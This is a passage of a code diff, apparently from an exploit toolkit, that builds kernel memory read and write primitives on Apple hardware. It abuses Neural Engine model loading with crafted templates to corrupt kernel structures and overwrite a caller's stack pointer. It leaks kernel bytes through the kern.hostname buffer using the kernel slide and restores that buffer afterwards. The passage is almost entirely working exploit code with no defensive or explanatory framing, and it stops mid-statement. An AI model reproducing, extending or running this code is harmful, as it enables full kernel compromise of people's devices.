+    BOOL h18Completed = _allowCompletedExactLoad &&
+        _profile->zeroMapCount == 2 && result &&
+        !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
+        result.numInputs == 16 && result.numOutputs == 2 && !result.loadError;
+    if (h18CompletedOut) *h18CompletedOut = h18Completed;
+    if (!result || (!h18Completed &&
+        ![self expectedFailResult:result op:@"write64_exact" error:error])) {
+        _exactScratchReady = NO;
+        if (!result && error && !*error) {
+            [self fail:@"write64_exact transport failure" code:29 error:error];
+        }
+        return NO;
+    }
+    return YES;
+}
+
+- (BOOL)zero64ExactAtAddress:(uint64_t)address error:(NSError **)error {
+    if (!_exactScratchReady) {
+        return [self fail:@"exact zero carrier requested before scratch ready"
+                         code:23 error:error];
+    }
+    if (![self validateAlignedWriteAddress:address error:error]) return NO;
+    const uint64_t base = self.scratchAddress;
+    const uint64_t procedure = base + kExactFakeProcedureOffset;
+    const uint64_t descriptor = base + kExactDescriptorOffset;
+    const uint64_t descriptorVector =
+        base + ExactDescriptorVectorOffset(_profile);
+    const uint64_t outputBegin = procedure + 0x118;
+    if (_exactDescriptorVectorNeedsRepair) {
+        if (![self write64MaxAtAddress:descriptorVector value:descriptor
+                                 error:error] ||
+            ![self write64MaxAtAddress:descriptorVector + sizeof(uint64_t)
+                                  value:descriptor error:error]) {
+            return NO;
+        }
+        _exactDescriptorVectorNeedsRepair = NO;
+        [self emit:[NSString stringWithFormat:
+            @"EXACT_VECTOR REPAIRED vector=%@ slots=2 descriptor=%@",
+            Hex64(descriptorVector), Hex64(descriptor)]];
+    }
+    if (!_exactZeroArmed) {
+        if (![self write64MaxAtAddress:procedure + 0xa0 value:1 error:error]) {
+            return NO;
+        }
+        _exactZeroArmed = YES;
+    }
+    if (_exactZeroBegin > address) {
+        if (outputBegin < _exactZeroBegin) {
+            return [self fail:[NSString stringWithFormat:
+                @"exact zero target %@ is above output vector field %@",
+                Hex64(address), Hex64(outputBegin)]
+                         code:23 error:error];
+        }
+        if (![self write64MaxAtAddress:outputBegin value:outputBegin
+                                 error:error]) return NO;
+        _exactZeroBegin = outputBegin;
+        if (![self loadExactCarrierModelForAddress:outputBegin
+                                    literalOneProbe:NO
+                                                 tag:[NSString stringWithFormat:
+                                                     @"zero-reset-%016llx",
+                                                     outputBegin]
+                                        h18Completed:NULL
+                                                 error:error]) return NO;
+        _exactZeroBegin = 0;
+    }
+    if (_exactZeroBegin < address) {
+        if (![self write64MaxAtAddress:outputBegin value:address
+                                 error:error]) return NO;
+        _exactZeroBegin = address;
+    }
+    if (![self loadExactCarrierModelForAddress:address
+                                literalOneProbe:NO
+                                             tag:[NSString stringWithFormat:
+                                                 @"zero-%016llx", address]
+                                    h18Completed:NULL
+                                             error:error]) return NO;
     return YES;
 }
 
@@ -2993,7 +3478,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     const uint64_t descriptor = base + kExactDescriptorOffset;
     const uint64_t bindDescriptor =
         base + kExactBindSentinelDescriptorOffset;
-    const uint64_t descriptorVector = base + kExactDescriptorVectorOffset;
+    const uint64_t descriptorVector =
+        base + ExactDescriptorVectorOffset(_profile);
     const uint64_t logVector = base + kExactLogVectorOffset;
     const uint64_t logBuffer = base + kExactLogBufferOffset;
     const BOOL accumulatorOneProbe =
@@ -3004,7 +3490,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                &traceCounter) ||
         !IsCanonicalKernelAddress(traceCounter) ||
         (!h12DirectZero &&
-         ![self zero64AtAddress:traceCounter error:error])) {
+         ![self legacyZero64AtAddress:traceCounter loadResult:NULL
+                                  error:error])) {
         _exactScratchReady = NO;
         return NO;
     }
@@ -3013,13 +3500,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         Hex64(traceCounter), h12DirectZero]];
 
     if (_exactDescriptorVectorNeedsRepair) {
-        const uint64_t repairOffsets[] = {
-            kReadAuxLinkOffset,
-            kReadEnvelopeOffset,
-        };
-        for (NSUInteger i = 0;
-             i < sizeof(repairOffsets) / sizeof(repairOffsets[0]); ++i) {
-            if (![self bootstrapWrite64AtAddress:base + repairOffsets[i]
+        for (NSUInteger i = 0; i < kExactBindVectorCapacity; ++i) {
+            if (![self bootstrapWrite64AtAddress:
+                    descriptorVector + i * sizeof(uint64_t)
                                            value:descriptor
                                            error:error]) {
                 _exactScratchReady = NO;
@@ -3028,8 +3511,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         _exactDescriptorVectorNeedsRepair = NO;
         [self emit:[NSString stringWithFormat:
-            @"EXACT_VECTOR REPAIRED vector=%@ slots=2 descriptor=%@",
-            Hex64(descriptorVector), Hex64(descriptor)]];
+            @"EXACT_VECTOR REPAIRED vector=%@ slots=%lu descriptor=%@",
+            Hex64(descriptorVector),
+            (unsigned long)kExactBindVectorCapacity, Hex64(descriptor)]];
     }
 
     struct {
@@ -3050,7 +3534,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // ca9b14 stores directly at begin[index], not through an element.
     EXACT_CONTROL(procedure + 0x118, address);
     EXACT_CONTROL(procedure + 0x120, targetEnd);
-    EXACT_CONTROL(logVector + 0x10, logBuffer);
+    if (!UsesHeapExactLogVector(_profile)) {
+        EXACT_CONTROL(logVector + 0x10, logBuffer);
+    }
     if (accumulatorOneProbe) {
         EXACT_CONTROL(procedure + 0x1f0, 1);
     }
@@ -3100,84 +3586,27 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         [self emit:@"EXACT_WRITE CONTROL_SETTLE h18_pre_carrier_ms=1200"];
     }
 
-    if (_exactWriteTemplate.length != 81920 ||
-        Read64(_exactWriteTemplate, 0xd8) != 0x33c0 ||
-        Read32(_exactWriteTemplate, 0xec) != 406 ||
-        Read32(_exactWriteTemplate, 0xbcc) != 126 ||
-        Read32(_exactWriteTemplate, 0xbd0) != 0x3000 ||
-        Read32(_exactWriteTemplate, 0x6600) != 97 ||
-        Read32(_exactWriteTemplate, 0x6734) != 98 ||
-        Read32(_exactWriteTemplate, 0x6d38) != 103 ||
-        Read32(_exactWriteTemplate, 0x6e6c) != 104 ||
-        Read32(_exactWriteTemplate, 0x6fa0) != 165 ||
-        Read32(_exactWriteTemplate, 0x70d4) != 166 ||
-        Read32(_exactWriteTemplate, 0x6638) != 0 ||
-        Read32(_exactWriteTemplate, 0x676c) != 0 ||
-        Read32(_exactWriteTemplate, 0x6d70) != 0 ||
-        Read32(_exactWriteTemplate, 0x6ea4) != 0 ||
-        Read32(_exactWriteTemplate, 0x6fd8) != 0 ||
-        Read32(_exactWriteTemplate, 0x710c) != 0 ||
-        Read32(_exactWriteTemplate, 0x71dc) != 0x675 ||
-        Read32(_exactWriteTemplate, 0x71e0) != 0 ||
-        Read32(_exactWriteTemplate, 0x71e4) != 0x676 ||
-        Read32(_exactWriteTemplate, 0x71e8) != 0 ||
-        Read64(_exactWriteTemplate, 0x5158) != 0xf8) {
-        _exactScratchReady = NO;
-        return [self fail:@"write64_exact template scalar mismatch"
-                         code:29 error:error];
-    }
-    NSMutableData *model = [_exactWriteTemplate mutableCopy];
     const BOOL literalOneProbe =
         [NSProcessInfo.processInfo.arguments
             containsObject:@"--exact-literal-one-probe"];
-    // H16 reloads the caller's procedure pointer from main-sp+0xe0, while
-    // H18 reloads it from main-sp+0xd8.  Each output plane advances four
-    // bytes, so the persistent caller-stack overwrite moves back two planes
-    // on H18.  The callee-saved x22/x19 lanes remain 97/98 and 103/104.
-    const BOOL h18ExactLayout = _profile->zeroMapCount == 2;
-    const uint32_t callerProcedureLowPlane = h18ExactLayout ? 163 : 165;
-    const uint32_t callerProcedureHighPlane =
-        callerProcedureLowPlane + 1;
-    BOOL patched =
-        Write32(model, 0x6638, (uint32_t)context) &&
-        Write32(model, 0x676c, (uint32_t)(context >> 32)) &&
-        Write32(model, 0x6d70, (uint32_t)procedure) &&
-        Write32(model, 0x6ea4, (uint32_t)(procedure >> 32)) &&
-        Write32(model, 0x6fd8, (uint32_t)procedure) &&
-        Write32(model, 0x710c, (uint32_t)(procedure >> 32)) &&
-        Write32(model, 0x6fa0, callerProcedureLowPlane) &&
-        Write32(model, 0x70d4, callerProcedureHighPlane) &&
-        (!literalOneProbe || Write32(model, 0x71e0, 1)) &&
-        Write64(model, 0x5158, 0);
-    if (!patched) {
-        _exactScratchReady = NO;
-        return [self fail:@"write64_exact model patch failed"
-                         code:29 error:error];
-    }
-
+    const uint32_t callerProcedureLowPlane =
+        _profile->exactCallerProcedureLowPlane ?
+            _profile->exactCallerProcedureLowPlane :
+            (_profile->zeroMapCount == 2 ? 163 : 165);
     [self emit:[NSString stringWithFormat:
         @"write64_exact begin target=%@ value=%@ planes=%u/%u/%u/%u/%u/%u literal_one_probe=%d",
         Hex64(address), Hex64(value), 97, 98, 103, 104,
-        callerProcedureLowPlane, callerProcedureHighPlane, literalOneProbe]];
+        callerProcedureLowPlane, callerProcedureLowPlane + 1,
+        literalOneProbe]];
     uint64_t carrierStart = mach_absolute_time();
-    KRWModelLoadResult *result = [_transport loadModelData:model
-        tag:[NSString stringWithFormat:@"exact-%016llx-%016llx",
-            address, value] error:error];
-    [self emit:[NSString stringWithFormat:
-        @"write64_exact transport loaded=%d exception=%d handle=%llu inputs=%u outputs=%u error=%@ allow_completed=%d",
-        result.loaded, result.exceptionRaised, result.programHandle,
-        result.numInputs, result.numOutputs,
-        result.errorChain ?: @"missing-result", _allowCompletedExactLoad]];
-    BOOL h18Completed = _allowCompletedExactLoad &&
-        _profile->zeroMapCount == 2 && result &&
-        !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
-        result.numInputs == 16 && result.numOutputs == 2 && !result.loadError;
-    if (!result || (!h18Completed &&
-        ![self expectedFailResult:result op:@"write64_exact" error:error])) {
-        _exactScratchReady = NO;
-        if (!result && error && !*error) {
-            [self fail:@"write64_exact transport failure" code:29 error:error];
-        }
+    BOOL h18Completed = NO;
+    if (![self loadExactCarrierModelForAddress:address
+                                literalOneProbe:literalOneProbe
+                                           tag:[NSString stringWithFormat:
+                                               @"exact-%016llx-%016llx",
+                                               address, value]
+                                  h18Completed:&h18Completed
+                                           error:error]) {
         return NO;
     }
     uint64_t carrierMs = ElapsedMilliseconds(carrierStart);
@@ -3208,6 +3637,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
 - (BOOL)prepareReadContextForTarget:(uint64_t)address
                               error:(NSError **)error {
+    if (UsesExactZeroCarrier(_profile) && !_freshScratchClaimed) {
+        return [self fail:
+            @"fresh-scratch guard: read setup requested before fresh-scratch claim"
+                     code:95 error:error];
+    }
     uint64_t setupStart = mach_absolute_time();
     uint64_t targetEnd = 0;
     if (!IsCanonicalKernelAddress(address) || (address & 3) || address < 0x40 ||
@@ -3233,6 +3667,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     const BOOL hasPostObjectLink =
         _profile->readPostObjectLinkOffset != 0;
     const BOOL resetTraceCounter =
+        !UsesExactZeroCarrier(_profile) &&
         !__builtin_add_overflow(_profile->scratchBase,
                                 _profile->scratchSize,
                                 &staticScratchEnd) &&
@@ -3291,10 +3726,20 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                                error:error]) return NO;
                 retargetLoads += 2;
             }
-            if (![self bootstrapWrite64AtAddress:f + kReadEnvelopeOffset
+            if (envelope >= _readContextEnvelope) {
+                if (![self write64MaxAtAddress:f + kReadEnvelopeOffset
                                            value:envelope
                                            error:error]) return NO;
-            retargetLoads += 2;
+                retargetLoads += 1;
+            } else {
+                if (![self bootstrapWrite64AtAddress:f + kReadEnvelopeOffset
+                                               value:envelope
+                                               error:error]) return NO;
+                retargetLoads += 2;
+            }
+            if (ExactDescriptorVectorOverlapsReadLinks(_profile)) {
+                _exactDescriptorVectorNeedsRepair = YES;
+            }
             _readContextEnvelope = envelope;
         }
         [self emit:[NSString stringWithFormat:
@@ -3329,7 +3774,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // build's linker tail is zero-filled by the Mach-O loader and has no
     // runtime owner, so preserve those zeros instead of "arming" them with a
     // carrier that would turn a post-copy null check into a bad pointer.
-    const NSUInteger zeroFieldCount = h12NativeReadCarrier ? 0 :
+    // Fresh-boot exact-zero profiles likewise keep these fields at loader
+    // zero; avoid spending ANE loads to clear values that are already zero.
+    const BOOL freshExactScratch = UsesExactZeroCarrier(_profile);
+    const NSUInteger zeroFieldCount =
+        (h12NativeReadCarrier || freshExactScratch) ? 0 :
         sizeof(zeroFields) / sizeof(zeroFields[0]);
     for (NSUInteger i = 0; i < zeroFieldCount; ++i) {
         if (![self zero64AtAddress:zeroFields[i] error:error]) return NO;
@@ -3342,24 +3791,33 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 ElapsedMilliseconds(setupStart)]];
         }
     }
-    if (![self bootstrapWrite64AtAddress:f + 0x28 value:childA error:error]) return NO;
-    completedLoads += 2;
+    if (!(freshExactScratch ?
+          [self write64MaxAtAddress:f + 0x28 value:childA error:error] :
+          [self bootstrapWrite64AtAddress:f + 0x28 value:childA
+                                      error:error])) return NO;
+    completedLoads += freshExactScratch ? 1 : 2;
     [self emit:[NSString stringWithFormat:
         @"READ_SETUP PROGRESS phase=links current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
         (unsigned long)completedLoads, (unsigned long)totalLoads,
         Hex64(f + 0x28),
         ElapsedMilliseconds(setupStart)]];
-    if (![self bootstrapWrite64AtAddress:f + 0x30 value:childB error:error]) return NO;
-    completedLoads += 2;
+    if (!(freshExactScratch ?
+          [self write64MaxAtAddress:f + 0x30 value:childB error:error] :
+          [self bootstrapWrite64AtAddress:f + 0x30 value:childB
+                                      error:error])) return NO;
+    completedLoads += freshExactScratch ? 1 : 2;
     [self emit:[NSString stringWithFormat:
         @"READ_SETUP PROGRESS phase=links current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
         (unsigned long)completedLoads, (unsigned long)totalLoads,
         Hex64(f + 0x30),
         ElapsedMilliseconds(setupStart)]];
     if (!h12NativeReadCarrier) {
-        if (![self bootstrapWrite64AtAddress:aux + 0x48
-                                       value:0x100 error:error]) return NO;
-        completedLoads += 2;
+        if (!(freshExactScratch ?
+              [self write64MaxAtAddress:aux + 0x48 value:0x100
+                                  error:error] :
+              [self bootstrapWrite64AtAddress:aux + 0x48 value:0x100
+                                          error:error])) return NO;
+        completedLoads += freshExactScratch ? 1 : 2;
         [self emit:[NSString stringWithFormat:
             @"READ_SETUP PROGRESS phase=links current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
             (unsigned long)completedLoads, (unsigned long)totalLoads,
@@ -3379,16 +3837,26 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             Hex64(postObjectLink), Hex64(aux), Hex64(envelope),
             ElapsedMilliseconds(setupStart)]];
     }
-    _exactDescriptorVectorNeedsRepair = YES;
-    if (![self bootstrapWrite64AtAddress:f + kReadAuxLinkOffset
-                                   value:aux error:error]) return NO;
-    completedLoads += 2;
+    if (!(freshExactScratch ?
+          [self write64MaxAtAddress:f + kReadAuxLinkOffset value:aux
+                               error:error] :
+          [self bootstrapWrite64AtAddress:f + kReadAuxLinkOffset
+                                       value:aux error:error])) return NO;
+    completedLoads += freshExactScratch ? 1 : 2;
     [self emit:[NSString stringWithFormat:
         @"READ_SETUP PROGRESS phase=links current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
         (unsigned long)completedLoads, (unsigned long)totalLoads,
         Hex64(f + kReadAuxLinkOffset), ElapsedMilliseconds(setupStart)]];
-    if (![self bootstrapWrite64AtAddress:f + kReadEnvelopeOffset
-                                   value:envelope error:error]) return NO;
+    if (!(freshExactScratch ?
+          [self write64MaxAtAddress:f + kReadEnvelopeOffset value:envelope
+                               error:error] :
+          [self bootstrapWrite64AtAddress:f + kReadEnvelopeOffset
+                                       value:envelope error:error])) return NO;
+    if (ExactDescriptorVectorOverlapsReadLinks(_profile)) {
+        // Legacy overlay profiles keep the exact descriptor vector in these
+        // read links; repair it before the next exact write.
+        _exactDescriptorVectorNeedsRepair = YES;
+    }
     _readContextEnvelope = envelope;
     _readContextReady = YES;
     [self emit:[NSString stringWithFormat:
@@ -3396,6 +3864,265 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         Hex64(f), Hex64(aux), Hex64(address), (unsigned long)totalLoads,
         ElapsedMilliseconds(setupStart)]];
     return YES;
+}
+
+- (NSData *)readCarrierModelForSink:(uint64_t)sink
+                              error:(NSError **)error {
+    if (UsesH12NativeReadCarrier(_profile) || !_genericReadLayoutReady ||
+        !GenericReadCarrierMatchesProfile(
+            _readTemplate, _profile, &_genericReadLayout)) {
+        [self fail:@"read template scalar mismatch" code:32 error:error];
+        return nil;
+    }
+    NSMutableData *model = [_readTemplate mutableCopy];
+    if (!model ||
+        !PatchGenericReadCarrier(_readTemplate, model, _profile,
+                                 &_genericReadLayout, sink,
+                                 self.scratchAddress)) {
+        [self fail:@"read model patch failed" code:34 error:error];
+        return nil;
+    }
+    return model;
+}
+
+- (BOOL)restoreHostnameReadoutBufferAtBase:(uint64_t)hostname
+                                     error:(NSError **)error {
+    const int64_t leadingZeroOffsets[] = { -0x50, -0x48, -8 };
+    for (NSUInteger i = 0;
+         i < sizeof(leadingZeroOffsets) /
+             sizeof(leadingZeroOffsets[0]); ++i) {
+        if (![self zero64AtAddress:hostname + leadingZeroOffsets[i]
+                             error:error]) return NO;
+    }
+    const uint8_t *bytes = _hostnameReadoutOriginal.bytes;
+    NSUInteger length = _hostnameReadoutOriginal.length;
+    NSUInteger total = length + 1;
+    uint64_t firstWord = 0;
+    for (NSUInteger i = 0; i < 8; ++i) {
+        if (i < length) {
+            firstWord |= (uint64_t)bytes[i] << (8 * i);
+        }
+    }
+    if (_hostnameOriginalHigh32Valid) {
+        firstWord = (firstWord & 0xffffffffULL) |
+            (_hostnameOriginalHigh32 << 32);
+    }
+    if (![self bootstrapWrite64AtAddress:hostname value:firstWord
+                                   error:error]) return NO;
+    const int64_t trailingZeroOffsets[] = {
+        0x40, 0x48, 0x58, 0x60, 0x70, 0x78,
+    };
+    for (NSUInteger i = 0;
+         i < sizeof(trailingZeroOffsets) /
+             sizeof(trailingZeroOffsets[0]); ++i) {
+        if (![self zero64AtAddress:hostname + trailingZeroOffsets[i]
+                             error:error]) return NO;
+    }
+    for (NSUInteger offset = 8; offset < total; offset += 8) {
+        uint64_t word = 0;
+        for (NSUInteger i = 0; i < 8; ++i) {
+            NSUInteger index = offset + i;
+            if (index < length) {
+                word |= (uint64_t)bytes[index] << (8 * i);
+            }
+        }
+        if (![self bootstrapWrite64AtAddress:hostname + offset
+                                       value:word error:error]) return NO;
+    }
+    return YES;
+}
+
+- (BOOL)read32AtAddress:(uint64_t)address
+            fieldOffset:(uint64_t)fieldOffset
+               hostname:(uint64_t)hostname
+             useSentinel:(BOOL)useSentinel
+                  value:(uint32_t *)valueOut
+                  error:(NSError **)error {
+    uint32_t result = 0;
+    uint32_t shift = 0;
+    while (shift < 4) {
+        uint64_t sink = hostname - (uint64_t)shift - fieldOffset;
+        NSData *model = [self readCarrierModelForSink:sink error:error];
+        if (!model) return NO;
+        if (useSentinel) {
+            uint64_t sentinel =
+                ((uint64_t)_hostnameOriginalHigh32 << 32) | 0xffffffffULL;
+            if (![self write64MaxAtAddress:hostname value:sentinel
+                                     error:error]) return NO;
+        }
+        char before[256] = {0};
+        size_t beforeUsed = 0;
+        if (!HostnameReadoutCopy(before, sizeof(before), &beforeUsed)) {
+            return [self fail:@"kern.hostname pre-load read failed"
+                         code:42 error:error];
+        }
+        char after[256] = {0};
+        size_t afterUsed = 0;
+        BOOL observed = NO;
+        KRWModelLoadResult *lastResult = nil;
+        NSError *lastError = nil;
+        for (NSUInteger attempt = 0;
+             attempt < kReadCarrierAttemptLimit; ++attempt) {
+            NSError *loadError = nil;
+            [_transport setStopReadRetriesAfterObservedStore:YES];
+            KRWModelLoadResult *loadResult = [_transport loadModelData:model
+                tag:[NSString stringWithFormat:@"read-%016llx-%c%u-%lu",
+                    address, fieldOffset == 0x90 ? 'h' : 'l',
+                    (unsigned)shift, (unsigned long)attempt]
+                error:&loadError];
+            [_transport setStopReadRetriesAfterObservedStore:NO];
+            if (!loadResult) {
+                lastError = loadError;
+                usleep(50 * 1000);
+                continue;
+            }
+            lastResult = loadResult;
+            if (shift > 0) {
+                // The carrier stores four result bytes at hostname-shift.
+                // For shift 1..3 the leading result bytes overlap the last
+                // bytes of the hostname lock at hostname-8..-1. Only nonzero
+                // target bytes can dirty the lock; skipped prefix bytes are
+                // known zero, so all-zero reads leave it clear.
+                uint32_t prefixMask = shift >= 4 ? 0xffffffffU :
+                    ((1U << (8 * shift)) - 1U);
+                if ((result & prefixMask) != 0) {
+                    if (![self zero64AtAddress:hostname - 8 error:error]) {
+                        return NO;
+                    }
+                }
+            }
+            memset(after, 0, sizeof(after));
+            afterUsed = 0;
+            if (!HostnameReadoutCopy(after, sizeof(after), &afterUsed)) {
+                lastError = [NSError errorWithDomain:KRWErrorDomain code:42
+                    userInfo:@{NSLocalizedDescriptionKey:
+                        @"kern.hostname post-load read failed"}];
+                usleep(50 * 1000);
+                continue;
+            }
+            BOOL changed = afterUsed != beforeUsed ||
+                memcmp(after, before, beforeUsed) != 0;
+            if (changed) {
+                observed = YES;
+                break;
+            }
+            usleep(50 * 1000);
+        }
+        if (!observed) {
+            return [self fail:[NSString stringWithFormat:
+                @"hostname read carrier did not write target=%@ shift=%u loaded=%d handle=%llu error=%@",
+                Hex64(address), (unsigned)shift,
+                lastResult ? lastResult.loaded : 0,
+                lastResult ? lastResult.programHandle : 0ULL,
+                lastResult ? (lastResult.errorChain ?: @"missing-result") :
+                    (lastError.localizedDescription ?: @"transport failure")]
+                         code:43 error:error];
+        }
+        size_t need = (size_t)(4 - shift);
+        size_t take = afterUsed < need ? afterUsed : need;
+        for (size_t i = 0; i < take; ++i) {
+            result |= (uint32_t)(uint8_t)after[i] <<
+                (8 * (shift + (uint32_t)i));
+        }
+        if (take < need) {
+            shift += (uint32_t)take + 1;
+        } else {
+            shift += (uint32_t)take;
+        }
+    }
+    if (valueOut) *valueOut = result;
+    return YES;
+}
+
+- (BOOL)bootstrapReadViaHostnameAtAddress:(uint64_t)address
+                                    value:(uint64_t *)value
+                                    error:(NSError **)error {
+    uint64_t hostname = 0;
+    uint64_t imageEnd = 0;
+    if (__builtin_add_overflow(_profile->hostnameReadoutBase, self.slide,
+                               &hostname) ||
+        hostname < self.runtimeKernelBase ||
+        __builtin_add_overflow(self.runtimeKernelBase,
+                               _profile->imageSize, &imageEnd) ||
+        hostname + 0x100 < hostname || hostname + 0x100 > imageEnd) {
+        return [self fail:@"hostname readout base is outside target profile"
+                     code:33 error:error];
+    }
+    if (!_hostnameReadoutOriginal) {
+        char buffer[256] = {0};
+        size_t used = 0;
+        if (!HostnameReadoutCopy(buffer, sizeof(buffer), &used)) {
+            return [self fail:@"kern.hostname baseline read failed"
+                         code:42 error:error];
+        }
+        _hostnameReadoutOriginal = [NSData dataWithBytes:buffer length:used];
+        uint64_t highAddress = 0;
+        if (__builtin_add_overflow(hostname, 4ULL, &highAddress) ||
+            ![self prepareReadContextForTarget:highAddress error:error]) {
+            return NO;
+        }
+        uint32_t originalHigh = 0;
+        if (![self read32AtAddress:highAddress fieldOffset:0x48
+                          hostname:hostname useSentinel:NO
+                             value:&originalHigh error:error]) {
+            NSError *ignored = nil;
+            [self restoreHostnameReadoutBufferAtBase:hostname
+                                               error:&ignored];
+            return NO;
+        }
+        _hostnameOriginalHigh32 = originalHigh;
+        _hostnameOriginalHigh32Valid = YES;
+        _hostnameReadoutDirty = YES;
+        [self emit:[NSString stringWithFormat:
+            @"HOSTNAME SNAPSHOT high=0x%08x baseline_len=%lu",
+            originalHigh, (unsigned long)_hostnameReadoutOriginal.length]];
+    }
+    uint64_t highAddress = 0;
+    if (__builtin_add_overflow(address, 4ULL, &highAddress)) {
+        return [self fail:@"hostname read target overflow"
+                     code:33 error:error];
+    }
+    uint32_t low = 0;
+    uint32_t high = 0;
+    BOOL ok = [self prepareReadContextForTarget:address error:error] &&
+        [self read32AtAddress:address fieldOffset:0x48 hostname:hostname
+                  useSentinel:YES value:&low error:error] &&
+        [self prepareReadContextForTarget:highAddress error:error] &&
+        [self read32AtAddress:highAddress fieldOffset:0x48 hostname:hostname
+                  useSentinel:YES value:&high error:error];
+    if (!ok) {
+        [self emit:@"HOSTNAME READ FAILED; restoring buffer"];
+        NSError *ignored = nil;
+        [self restoreHostnameReadoutBufferAtBase:hostname error:&ignored];
+        return NO;
+    }
+    uint64_t decoded = ((uint64_t)high << 32) | low;
+    _hostnameReadoutDirty = YES;
+    if (value) *value = decoded;
+    [self emit:[NSString stringWithFormat:
+        @"kread64 HOSTNAME PASS target=%@ value=%@ low=0x%08x high=0x%08x",
+        Hex64(address), Hex64(decoded), low, high]];
+    return YES;
+}
+
+- (BOOL)restoreHostnameReadoutIfNeededWithError:(NSError **)error {
+    if (_profile->hostnameReadoutBase == 0 || !_hostnameReadoutDirty ||
+        !_hostnameReadoutOriginal) return YES;
+    uint64_t hostname = 0;
+    if (__builtin_add_overflow(_profile->hostnameReadoutBase, self.slide,
+                               &hostname)) {
+        return [self fail:@"hostname readout base overflow"
+                     code:33 error:error];
+    }
+    BOOL ok = [self restoreHostnameReadoutBufferAtBase:hostname error:error];
+    if (ok) {
+        _hostnameReadoutDirty = NO;
+        [self emit:[NSString stringWithFormat:
+            @"HOSTNAME RESTORE PASS high=0x%08x baseline_len=%lu",
+            (unsigned)_hostnameOriginalHigh32,
+            (unsigned long)_hostnameReadoutOriginal.length]];
+    }
+    return ok;
 }
 
 - (BOOL)read64AtAddress:(uint64_t)address
@@ -3410,6 +4137,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t readStart = mach_absolute_time();
     if (!self.ready && ![self initializeWithError:error]) return NO;
     if (![self prepareReadContextForTarget:address error:error]) return NO;
+    if (_profile->hostnameReadoutBase != 0) {
+        return [self bootstrapReadViaHostnameAtAddress:address
+                                                  value:value
+                                                  error:error];
+    }
     const BOOL h12NativeReadCarrier =
         UsesH12NativeReadCarrier(_profile);
     uint64_t setupMs = ElapsedMilliseconds(readStart);
@@ -6261,6 +6993,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         ![self endBulkReadSessionWithError:error]) return NO;
     if (_socketCarrierActive &&
         ![self closeStableSocketCarrierWithError:error]) return NO;
+    if (![self restoreHostnameReadoutIfNeededWithError:error]) return NO;
     [self emit:@"KRW DEINIT PASS relay_restored=1"];
     return YES;
 }
@@ -6310,10 +7043,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
     const uint64_t envelopeAddress =
         self.scratchAddress + kKernelDataProofOffset;
-    const uint64_t target = envelopeAddress + 3;
+    const BOOL alignedProofOnly = _profile->proofAlignedOnly != 0;
+    const uint64_t target = alignedProofOnly ?
+        envelopeAddress : envelopeAddress + 3;
+    const size_t proofSize = alignedProofOnly ? sizeof(uint64_t) : 13;
     [self emit:[NSString stringWithFormat:
-        @"PROOF PLAN read=%@ write_envelope=%@ write_target=%@ write_size=0xd",
-        Hex64(textAddress), Hex64(envelopeAddress), Hex64(target)]];
+        @"PROOF PLAN read=%@ write_envelope=%@ write_target=%@ write_size=0x%zx proof_mode=%@",
+        Hex64(textAddress), Hex64(envelopeAddress), Hex64(target), proofSize,
+        alignedProofOnly ? @"aligned-profile-gate" : @"unaligned-cross-qword"]];
     uint64_t reference = 0;
     uint64_t observedText = 0;
     NSError *readError = nil;
@@ -6337,6 +7074,106 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return YES;
     }
 
+    const uint64_t requiredProofCapabilities =
+        KRWCapabilityUnalignedBufferIO | KRWCapabilityCrossQwordIO |
+        KRWCapabilityCrossPageIO | KRWCapabilityNeighborPreserving;
+    if (alignedProofOnly) {
+        if ((self.capabilities & requiredProofCapabilities) != 0) {
+            return [self fail:
+                @"aligned-only proof profile still advertises full unaligned buffer capabilities"
+                         code:80 error:error];
+        }
+        // Explicitly gated aligned 8-byte proof for profiles whose guest
+        // carrier-load budget cannot complete the full 13-byte cross-qword
+        // sequence.  The profile row must omit the matching capability bits.
+        const uint64_t fixtureWord = 0x8080808080808080ULL;
+        uint8_t baseline[8] = {0};
+        uint8_t expected[8] = {0};
+        uint8_t observed[8] = {0};
+        uint8_t restored[8] = {0};
+        uint8_t marker[8] = {0};
+        NSError *writeError = nil;
+        if (![self write64MaxAtAddress:envelopeAddress value:fixtureWord
+                                 error:&writeError]) {
+            return [self fail:[NSString stringWithFormat:
+                @"proof fixture seed failed: %@",
+                writeError.localizedDescription ?: @"unknown"]
+                             code:80 error:error];
+        }
+        [self emit:[NSString stringWithFormat:
+            @"PROOF FIXTURE envelope=%@ fill=0x%016llx mode=aligned-profile-gate",
+            Hex64(envelopeAddress), fixtureWord]];
+        if (![self publicReadAtAddress:envelopeAddress output:baseline
+                                  size:sizeof(baseline) error:&writeError]) {
+            return [self fail:[NSString stringWithFormat:
+                @"scratch baseline read failed: %@",
+                writeError.localizedDescription ?: @"unknown"]
+                         code:80 error:error];
+        }
+        for (NSUInteger i = 0; i < sizeof(marker); ++i) {
+            marker[i] = baseline[i] ^ (uint8_t)(0x41 + i);
+        }
+        memcpy(expected, marker, sizeof(expected));
+        [self emit:[NSString stringWithFormat:
+            @"PROOF PHASE write target=%@ envelope=%@ size=0x%zx elapsed_ms=%llu",
+            Hex64(target), Hex64(envelopeAddress), sizeof(marker),
+            ElapsedMilliseconds(proofStart)]];
+        BOOL writeIssued = [self publicWriteAtAddress:target input:marker
+                                                 size:sizeof(marker)
+                                                error:&writeError];
+        BOOL writeObserved = writeIssued &&
+            [self publicReadAtAddress:envelopeAddress output:observed
